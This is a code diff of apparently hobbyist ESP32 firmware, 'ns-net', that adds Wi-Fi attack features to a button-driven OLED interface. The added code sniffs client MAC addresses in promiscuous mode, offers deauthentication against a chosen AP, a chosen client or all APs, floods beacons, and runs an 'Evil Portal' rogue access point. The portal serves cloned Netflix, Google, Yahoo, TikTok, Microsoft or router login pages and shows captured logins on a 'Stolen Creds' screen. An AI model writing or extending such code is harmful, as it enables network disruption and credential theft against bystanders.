 static void rebuild_ap_names(void){
     for(int i=0;i<ap_count;i++){
-        snprintf(ap_name_buf[i],sizeof(ap_name_buf[i]),"%.14s",aps[i].ssid);
+        snprintf(ap_name_buf[i],sizeof(ap_name_buf[i]),"%.18s",aps[i].ssid);
         ap_names[i]=ap_name_buf[i];
+    }
+}
+static void rebuild_client_names(void){
+    for(int i=0;i<client_count;i++){
+        const char *n=oui_name(clients[i].mac);
+        if(n) snprintf(client_name_buf[i],sizeof(client_name_buf[i]),"%s",n);
+        else  snprintf(client_name_buf[i],sizeof(client_name_buf[i]),"%02x:%02x:%02x",clients[i].mac[3],clients[i].mac[4],clients[i].mac[5]);
+        client_names[i]=client_name_buf[i];
     }
 }
 static void do_scan(void){
@@ -444,32 +671,71 @@ static void do_scan(void){
     xSemaphoreGive(wifi_mtx);
     rebuild_ap_names();
 }
+typedef struct { uint8_t src[6]; int8_t rssi; } snif_t;
+static volatile int snif_count=0;
+static snif_t snif_buf[64];
+static void snif_cb(void *buf, wifi_promiscuous_pkt_type_t type){
+    if(type!=WIFI_PKT_DATA && type!=WIFI_PKT_MGMT) return;
+    wifi_promiscuous_pkt_t *p=(wifi_promiscuous_pkt_t*)buf;
+    uint8_t *f=p->payload;
+    if(p->rx_ctrl.sig_len<24) return;
+    if(memcmp(f+10,aps[atk_ap].bssid,6)==0) return;
+    if(f[10]&0x01) return; 
+    for(int i=0;i<snif_count;i++)
+        if(memcmp(snif_buf[i].src,f+10,6)==0) return;
+    if(snif_count<64){
+        memcpy(snif_buf[snif_count].src,f+10,6);
+        snif_buf[snif_count].rssi=p->rx_ctrl.rssi;
+        snif_count++;
+    }
+}
 
-typedef enum { JOB_NONE=0, JOB_SCAN, JOB_START_AP, JOB_STOP_AP } job_t;
+typedef enum { JOB_NONE=0, JOB_SCAN, JOB_START_AP, JOB_STOP_AP, JOB_SNIFF } job_t;
 static volatile job_t job_req=JOB_NONE;
 static volatile bool  job_done=false;
-static volatile bool  scan_found=false;
 static void bg_task(void *arg){
     while(1){
         if(job_req==JOB_NONE){ vTaskDelay(pdMS_TO_TICKS(50)); continue; }
         job_t j=job_req; job_req=JOB_NONE;
-        if(j==JOB_SCAN){ do_scan(); scan_found=(ap_count>0); }
-        else if(j==JOB_START_AP){ start_evil_portal(evil_ssid); }
-        else if(j==JOB_STOP_AP){ stop_evil_portal(); }
+        if(j==JOB_SCAN) do_scan();
+        else if(j==JOB_START_AP) start_evil_portal(evil_ssid);
+        else if(j==JOB_STOP_AP) stop_evil_portal();
+        else if(j==JOB_SNIFF){
+            snif_count=0;
+            esp_wifi_set_promiscuous(true);
+            esp_wifi_set_promiscuous_rx_cb(snif_cb);
+            esp_wifi_set_channel(aps[atk_ap].ch,WIFI_SECOND_CHAN_NONE);
+            vTaskDelay(pdMS_TO_TICKS(4000));
+            esp_wifi_set_promiscuous_rx_cb(promisc_rx);
+            client_count=0;
+            for(int i=0;i<snif_count && i<MAX_CLIENTS;i++){
+                memcpy(clients[i].mac,snif_buf[i].src,6);
+                clients[i].rssi=snif_buf[i].rssi;
+                client_count++;
+            }
+            rebuild_client_names();
+        }
         job_done=true;
     }
 }
 
-/* ═══ SCREENS ═══ */
 typedef enum {
-    SCR_HOME, SCR_SCAN, SCR_AP_LIST, SCR_DEAUTH_RUN, SCR_BEACON_RUN,
-    SCR_EVIL_START, SCR_EVIL_RUN,
+    SCR_HOME, SCR_DEAUTH_MENU, SCR_SCAN, SCR_AP_LIST, SCR_CLIENT_SCAN,
+    SCR_CLIENT_LIST, SCR_DEAUTH_RUN, SCR_BEACON_RUN,
+    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET,
 } scr_t;
 
 static scr_t scr=SCR_HOME;
-static const char *home_items[]={"Deauth AP","Beacon Flood","Evil Portal"};
+static const char *home_items[]={"Deauth","Beacon Flood","Evil Portal"};
 #define HOME_N 3
-static int pending_action=0;
+static const char *deauth_items[]={"Deauth AP","Deauth Client","Deauth All"};
+#define DEAUTH_N 3
+static const char *evil_items[]={"Pick SSID","Pick Page","Start Portal","View Creds","Reset Creds"};
+#define EVIL_N 5
+
+static int pending_action=0;   
+static int pending_deauth=0;
+static int pending_evil=0;
 
 static TickType_t last_btn[3]={0};
 static TickType_t last_repeat[3]={0};
@@ -483,8 +749,7 @@ static bool btn(gpio_num_t pin,int i){
         last_btn[i] = n;
         last_repeat[i] = n;
     } else if(down && btn_was_down[i]){
-        if((n-last_btn[i])>pdMS_TO_TICKS(400) &&
-           (n-last_repeat[i])>pdMS_TO_TICKS(120)){
+        if((n-last_btn[i])>pdMS_TO_TICKS(400) && (n-last_repeat[i])>pdMS_TO_TICKS(120)){
             pressed = true;
             last_repeat[i] = n;
         }
@@ -499,172 +764,300 @@ static void ui_task(void *arg){
     TickType_t last_input=xTaskGetTickCount();
     bool idle_on=false;
     uint32_t last_mat=0;
-    bool was_moving=false;
-    bool force_first=true;
+    uint32_t last_flush=0;
 
     while(1){
         bool up =btn(BTN_UP,  2);
         bool dn =btn(BTN_DOWN,0);
         bool sel=btn(BTN_SEL, 1);
         bool any_btn = up||dn||sel;
-        uint32_t now=xTaskGetTickCount();
-        if(any_btn) last_input=now;
-
-        bool need_flush=false;
-        bool moving=false;
+        uint32_t now=(uint32_t)(xTaskGetTickCount()*portTICK_PERIOD_MS);
+        if(any_btn) last_input=xTaskGetTickCount();
 
         float target=(float)sel_idx;
-        if(sel_anim!=target){
-            float d=target-sel_anim;
-            if(d> 0.04f||d<-0.04f){ sel_anim+=d*0.30f; moving=true; }
-            else { sel_anim=target; need_flush=true; }
+        if(!anim_active || target != anim_to){
+            anim_from = sel_anim;
+            anim_to = target;
+            anim_start_ms = now;
+            anim_active = true;
         }
-        if(was_moving && !moving) need_flush=true;
-        was_moving=moving;
+        if(anim_active){
+            float t = (float)(now - anim_start_ms) / (float)ANIM_DURATION_MS;
+            if(t >= 1.0f){
+                sel_anim = anim_to;
+                anim_active = false;
+            } else {
+                float c1 = 1.70158f;
+                float c3 = c1 + 1.0f;
+                float u = t - 1.0f;
+                float ease = 1.0f + c3 * u * u * u + c1 * u * u;
+                sel_anim = anim_from + (anim_to - anim_from) * ease;
+            }
+        }
 
-        bool want_idle = (scr==SCR_HOME) && ((now-last_input)>pdMS_TO_TICKS(IDLE_MS));
-        if(want_idle){
-            if(!idle_on){ idle_on=true; mat_init(); last_mat=0; need_flush=true; }
-        } else {
-            idle_on=false;
-        }
+        bool want_idle = (scr==SCR_HOME) && ((now-last_input*portTICK_PERIOD_MS)>IDLE_MS);
+        if(want_idle && !idle_on){ idle_on=true; mat_init(); last_mat=0; }
+        else if(!want_idle) idle_on=false;
 
         oled_clear();
 
         if(idle_on){
-            ostr_si(2,0,"ns-net",1,false);
-            ohline(9);
             mat_draw();
-            ostr_si(2,55,"press any",1,false);
-            if(now-last_mat > pdMS_TO_TICKS(120)){
-                mat_step();
-                last_mat=now;
-                need_flush=true;
-            }
-        } else {
-            switch(scr){
-            case SCR_HOME:
-                draw_wheel(home_items,HOME_N,"ns-net");
-                if(up && sel_idx>0){ sel_idx--; need_flush=true; }
-                if(dn && sel_idx<HOME_N-1){ sel_idx++; need_flush=true; }
-                if(sel){
-                    pending_action=sel_idx;
-                    if(pending_action==1){
-                        atk_sent=0; beacon_idx=0;
-                        atk_mode=ATK_BEACON_SPAM; atk_active=true;
-                        scr=SCR_BEACON_RUN; need_flush=true;
-                    } else {
-                        job_req=JOB_SCAN; job_done=false;
-                        scr=SCR_SCAN; need_flush=true;
-                    }
-                    sel_idx=0; sel_anim=0;
-                }
-                break;
-            case SCR_SCAN:{
-                static int spin=0;
-                if(++spin>3) spin=0;
-                const char *dots[]={"   "," . "," ..","..."};
-                titlebar("Scanning");
-                ostr_si(4,24,dots[spin],1,false);
-                need_flush=true;
-                if(job_done){
-                    job_done=false;
-                    if(pending_action==2 && !scan_found) scr=SCR_HOME;
-                    else { scr=SCR_AP_LIST; sel_idx=0; sel_anim=0; }
-                    need_flush=true;
-                }
-                break;
-            }
-            case SCR_AP_LIST:
-                if(ap_count==0){
-                    titlebar("No APs");ostr_si(4,24,"none found",1,false);
-                    if(sel){ scr=SCR_HOME; sel_idx=0; sel_anim=0; need_flush=true; }
-                    break;
-                }
-                draw_wheel(ap_names,ap_count,"Pick AP");
-                {
-                    char info[24];
-                    snprintf(info,sizeof(info),"ch%d %ddBm",
-                        aps[sel_idx].ch,aps[sel_idx].rssi);
-                    ostr_si(2,58,info,1,false);
-                }
-                if(up && sel_idx>0){ sel_idx--; need_flush=true; }
-                if(dn && sel_idx<ap_count-1){ sel_idx++; need_flush=true; }
-                if(sel){
-                    atk_ap=sel_idx;
-                    if(pending_action==0){
-                        atk_sent=0;
-                        atk_mode=ATK_DEAUTH_AP; atk_active=true;
-                        scr=SCR_DEAUTH_RUN;
-                    } else if(pending_action==2){
-                        strncpy(evil_ssid,aps[atk_ap].ssid,32);
-                        job_req=JOB_START_AP; job_done=false;
-                        scr=SCR_EVIL_START;
-                    }
-                    sel_idx=0; sel_anim=0; need_flush=true;
-                }
-                break;
-            case SCR_DEAUTH_RUN:{
-                titlebar("Deauth AP");
-                char buf[24];
-                snprintf(buf,sizeof(buf),"%.14s",aps[atk_ap].ssid);
-                ostr_si(0,12,buf,1,false);
-                snprintf(buf,sizeof(buf),"ch%d",aps[atk_ap].ch);
-                ostr_si(0,22,buf,1,false);
-                snprintf(buf,sizeof(buf),"Sent: %lu",(unsigned long)atk_sent);
-                ostr_si(0,34,buf,1,false);
-                ostr_si(0,52,"OK = exit",1,false);
-                static uint32_t last_cnt=0xFFFFFFFF;
-                if(atk_sent!=last_cnt){ last_cnt=atk_sent; need_flush=true; }
-                if(sel){ atk_active=false; atk_mode=ATK_NONE; scr=SCR_HOME; sel_idx=0; sel_anim=0; need_flush=true; }
-                break;
-            }
-            case SCR_BEACON_RUN:{
-                titlebar("Beacon Flood");
-                char buf[24];
-                snprintf(buf,sizeof(buf),"Sent: %lu",(unsigned long)atk_sent);
-                ostr_si(0,14,buf,1,false);
-                ostr_si(0,26,funny_base[beacon_idx%N_FUNNY],1,false);
-                ostr_si(0,52,"OK = exit",1,false);
-                static uint32_t last_cnt2=0xFFFFFFFF;
-                if(atk_sent!=last_cnt2){ last_cnt2=atk_sent; need_flush=true; }
-                if(sel){ atk_active=false; atk_mode=ATK_NONE; scr=SCR_HOME; sel_idx=0; sel_anim=0; need_flush=true; }
-                break;
-            }
-            case SCR_EVIL_START:{
-                titlebar("Evil Portal");
-                ostr_si(4,24,"Starting AP...",1,false);
-                need_flush=true;
-                if(job_done){ job_done=false; scr=SCR_EVIL_RUN; need_flush=true; }
-                break;
-            }
-            case SCR_EVIL_RUN:{
-                titlebar("Evil Portal");
-                char buf[24];
-                snprintf(buf,sizeof(buf),"SSID:%.12s",evil_ssid);
-                ostr_si(0,12,buf,1,false);
-                snprintf(buf,sizeof(buf),"Creds: %d",creds_count);
-                ostr_si(0,24,buf,1,false);
-                if(creds_count>0)
-                    ostr_si(0,36,creds_buf[(creds_count-1)%MAX_CREDS],1,false);
-                ostr_si(0,52,"OK = exit",1,false);
-                static int last_creds=-1;
-                if(creds_count!=last_creds){ last_creds=creds_count; need_flush=true; }
-                if(sel){ job_req=JOB_STOP_AP; job_done=false; scr=SCR_HOME; sel_idx=0; sel_anim=0; need_flush=true; }
-                break;
-            }
-            }
+            if(now-last_mat > 80){ mat_step(); last_mat=now; }
+            oled_flush();
+            vTaskDelay(pdMS_TO_TICKS(15));
+            continue;
         }
 
-        if(force_first || need_flush || moving){
-            oled_flush();
-            force_first=false;
+        switch(scr){
+        case SCR_HOME:
+            draw_wheel(home_items,HOME_N,"ns-net");
+            if(up){ if(sel_idx>0) sel_idx--; }
+            if(dn && sel_idx<HOME_N-1) sel_idx++;
+            if(sel){
+                pending_action=sel_idx;
+                sel_idx=0; sel_anim=0; anim_active=false;
+                if(pending_action==0) scr=SCR_DEAUTH_MENU;
+                else if(pending_action==1){
+                    atk_sent=0; beacon_idx=0;
+                    atk_mode=ATK_BEACON_SPAM; atk_active=true;
+                    scr=SCR_BEACON_RUN;
+                } else scr=SCR_EVIL_MENU;
+            }
+            break;
+
+        case SCR_DEAUTH_MENU:
+            draw_list(deauth_items,DEAUTH_N,"Deauth");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<DEAUTH_N-1) sel_idx++;
+            if(sel){ pending_deauth=sel_idx; job_req=JOB_SCAN; job_done=false; scr=SCR_SCAN; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_EVIL_MENU:
+            draw_list(evil_items,EVIL_N,"Evil Portal");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<EVIL_N-1) sel_idx++;
+            if(sel){
+                pending_evil=sel_idx;
+                sel_idx=0; sel_anim=0; anim_active=false;
+                if(pending_evil==0) scr=SCR_EVIL_SSID;
+                else if(pending_evil==1) scr=SCR_EVIL_PAGE;
+                else if(pending_evil==2){
+                    snprintf(evil_ssid,sizeof(evil_ssid),"%s",ssid_presets[chosen_ssid_idx]);
+                    portal_page_idx=chosen_page_idx;
+                    job_req=JOB_START_AP; job_done=false;
+                    scr=SCR_EVIL_START;
+                }
+                else if(pending_evil==3) scr=SCR_EVIL_VIEW;
+                else if(pending_evil==4){
+                    creds_count=0;
+                    scr=SCR_EVIL_RESET;
+                }
+            }
+            break;
+
+        case SCR_EVIL_VIEW: {
+            /* Full screen text viewer for credentials */
+            titlebar("Stolen Creds");
+            
+            if(creds_count == 0){
+                ostr_si(4, 24, "No creds yet", 1, false);
+            } else {
+                /* Show the most recent 4 credentials. 
+                   Each credential is wrapped to 2 lines of 20 chars. */
+                int display_count = (creds_count > 4) ? 4 : creds_count;
+                int start_idx = creds_count - display_count;
+                
+                for(int i=0; i<display_count; i++) {
+                    int idx = (start_idx + i) % MAX_CREDS;
+                    char line1[22], line2[22];
+                    
+                    /* Split the raw HTTP body string into two visual lines */
+                    snprintf(line1, 22, "%.20s", creds_buf[idx]);
+                    int len = strlen(creds_buf[idx]);
+                    if(len > 20) {
+                        snprintf(line2, 22, "%.20s", creds_buf[idx] + 20);
+                    } else {
+                        line2[0] = '\0';
+                    }
+                    
+                    int y = 12 + (i * 12);
+                    ostr_si(0, y, line1, 1, false);
+                    if(line2[0] != '\0') {
+                        ostr_si(0, y+6, line2, 1, false);
+                    }
+                }
+            }
+            
+            /* Allow exiting back to the Evil Menu */
+            if(up || dn || sel) { 
+                scr=SCR_EVIL_MENU; 
+                sel_idx=0; 
+                sel_anim=0; 
+                anim_active=false; 
+            }
+            break;
         }
-        vTaskDelay(pdMS_TO_TICKS(moving?16:40));
+
+        case SCR_EVIL_RESET:
+            titlebar("Reset Creds");
+            ostr_si(4,24,"Cleared!",1,false);
+            if(sel) { scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_EVIL_SSID:
+            draw_list(ssid_presets,N_SSID_PRESETS,"Pick SSID");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<N_SSID_PRESETS-1) sel_idx++;
+            if(sel){ chosen_ssid_idx=sel_idx; scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_EVIL_PAGE:
+            draw_list(page_names,N_PAGES,"Pick Page");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<N_PAGES-1) sel_idx++;
+            if(sel){ chosen_page_idx=sel_idx; scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_SCAN:{
+            static int spin=0;
+            if(++spin>3) spin=0;
+            const char *dots[]={"   "," . "," ..","..."};
+            titlebar("Scanning");
+            ostr_si(4,24,dots[spin],1,false);
+            if(job_done){
+                job_done=false;
+                if(ap_count>0){ scr=SCR_AP_LIST; sel_idx=0; sel_anim=0; anim_active=false; }
+                else scr=SCR_DEAUTH_MENU;
+            }
+            break;
+        }
+
+        case SCR_AP_LIST:
+            if(ap_count==0){
+                titlebar("No APs");ostr_si(4,24,"none found",1,false);
+                if(sel){ scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+                break;
+            }
+            draw_wheel(ap_names,ap_count,"Pick AP");
+            {
+                char info[24];
+                snprintf(info,sizeof(info),"ch%d %ddBm",aps[sel_idx].ch,aps[sel_idx].rssi);
+                ostr_si(2,58,info,1,false);
+            }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<ap_count-1) sel_idx++;
+            if(sel){
+                atk_ap=sel_idx;
+                if(pending_deauth==0){
+                    atk_sent=0; atk_mode=ATK_DEAUTH_AP; atk_active=true;
+                    scr=SCR_DEAUTH_RUN;
+                } else if(pending_deauth==1){
+                    job_req=JOB_SNIFF; job_done=false;
+                    scr=SCR_CLIENT_SCAN;
+                } else if(pending_deauth==2){
+                    atk_sent=0; atk_all_idx=0; atk_mode=ATK_DEAUTH_ALL; atk_active=true;
+                    scr=SCR_DEAUTH_RUN;
+                }
+                sel_idx=0; sel_anim=0; anim_active=false;
+            }
+            break;
+
+        case SCR_CLIENT_SCAN:{
+            static int spin=0;
+            if(++spin>3) spin=0;
+            const char *dots[]={"   "," . "," ..","..."};
+            titlebar("Sniffing...");
+            ostr_si(4,24,dots[spin],1,false);
+            if(job_done){
+                job_done=false;
+                if(client_count>0){ scr=SCR_CLIENT_LIST; sel_idx=0; sel_anim=0; anim_active=false; }
+                else { scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+            }
+            break;
+        }
+
+        case SCR_CLIENT_LIST:
+            if(client_count==0){
+                titlebar("No clients");ostr_si(4,24,"none",1,false);
+                if(sel){ scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+                break;
+            }
+            draw_list(client_names,client_count,"Pick client");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<client_count-1) sel_idx++;
+            if(sel){
+                atk_client=sel_idx;
+                atk_sent=0; atk_mode=ATK_DEAUTH_CLIENT; atk_active=true;
+                scr=SCR_DEAUTH_RUN;
+                sel_idx=0; sel_anim=0; anim_active=false;
+            }
+            break;
+
+        case SCR_DEAUTH_RUN:{
+            titlebar("Deauth");
+            char buf[24];
+            if(atk_mode==ATK_DEAUTH_AP) snprintf(buf,sizeof(buf),"%.18s",aps[atk_ap].ssid);
+            else if(atk_mode==ATK_DEAUTH_CLIENT) snprintf(buf,sizeof(buf),"client kick");
+            else snprintf(buf,sizeof(buf),"all APs");
+            ostr_si(0,12,buf,1,false);
+            snprintf(buf,sizeof(buf),"Sent: %lu",(unsigned long)atk_sent);
+            ostr_si(0,34,buf,1,false);
+            ostr_si(0,52,"OK = exit",1,false);
+            if(sel){ atk_active=false; atk_mode=ATK_NONE; scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+        }
+
+        case SCR_BEACON_RUN:{
+            titlebar("Beacon Flood");
+            char buf[24];
+            snprintf(buf,sizeof(buf),"Sent: %lu",(unsigned long)atk_sent);
+            ostr_si(0,14,buf,1,false);
+            char fb2[22];snprintf(fb2,sizeof(fb2),"%.20s",funny_base[beacon_idx%N_FUNNY]);
+            ostr_si(0,26,fb2,1,false);
+            ostr_si(0,52,"OK = exit",1,false);
+            if(sel){ atk_active=false; atk_mode=ATK_NONE; scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+        }
+
+        case SCR_EVIL_START:
+            titlebar("Evil Portal");
+            ostr_si(4,24,"Starting...",1,false);
+            if(job_done){ job_done=false; scr=SCR_EVIL_RUN; }
+            break;
+
+        case SCR_EVIL_RUN:{
+            titlebar("Evil Portal");
+            char buf[24];
+            snprintf(buf,sizeof(buf),"SSID:%.12s",evil_ssid);
+            ostr_si(0,12,buf,1,false);
+            snprintf(buf,sizeof(buf),"Page:%.10s",page_names[portal_page_idx]);
+            ostr_si(0,22,buf,1,false);
+            snprintf(buf,sizeof(buf),"Creds: %d",creds_count);
+            ostr_si(0,32,buf,1,false);
+            if(creds_count>0){
+                char cb[22];snprintf(cb,sizeof(cb),"%.20s",creds_buf[(creds_count-1)%MAX_CREDS]);
+                ostr_si(0,42,cb,1,false);
+            }
+            ostr_si(0,54,"OK = exit",1,false);
+            if(sel){ job_req=JOB_STOP_AP; job_done=false; scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+        }
+        }
+
+        bool live=(scr==SCR_DEAUTH_RUN||scr==SCR_BEACON_RUN||scr==SCR_EVIL_RUN);
+        bool animating = anim_active;
+        TickType_t interval = animating ? 0 : (live ? pdMS_TO_TICKS(60) : pdMS_TO_TICKS(200));
+        if(any_btn || interval==0 || (xTaskGetTickCount()-last_flush)>=interval){
+            oled_flush();
+            last_flush=xTaskGetTickCount();
+        }
+
+        TickType_t elapsed = xTaskGetTickCount() - (now / portTICK_PERIOD_MS);
+        if(elapsed < pdMS_TO_TICKS(16)) vTaskDelay(pdMS_TO_TICKS(16) - elapsed);
     }
 }
 
-/* ═══ MAIN ═══ */
 void app_main(void){
     nvs_flash_init();
     gpio_config_t io={
@@ -673,14 +1066,19 @@ void app_main(void){
         .pull_down_en=GPIO_PULLDOWN_DISABLE,.intr_type=GPIO_INTR_DISABLE,
     };
     gpio_config(&io);
-
     oled_init();
     oled_clear();
-    /* boot splash */
     ostr_si(4,10,"ns-net",2,false);
     ostr_si(4,32,"booting...",1,false);
     oled_flush();
     vTaskDelay(pdMS_TO_TICKS(300));
+
+    page_htmls[0]=page_netflix;
+    page_htmls[1]=page_google;
+    page_htmls[2]=page_yahoo;
+    page_htmls[3]=page_tiktok;
+    page_htmls[4]=page_microsoft;
+    page_htmls[5]=page_router;
 
     esp_netif_init();
     esp_event_loop_create_default();
@@ -691,9 +1089,6 @@ void app_main(void){
     esp_wifi_set_storage(WIFI_STORAGE_RAM);
     esp_wifi_set_mode(WIFI_MODE_STA);
     esp_wifi_start();
-    esp_wifi_connect();
-    vTaskDelay(pdMS_TO_TICKS(500));
-    esp_wifi_disconnect();
     esp_wifi_set_promiscuous(true);
     esp_wifi_set_promiscuous_rx_cb(promisc_rx);
 
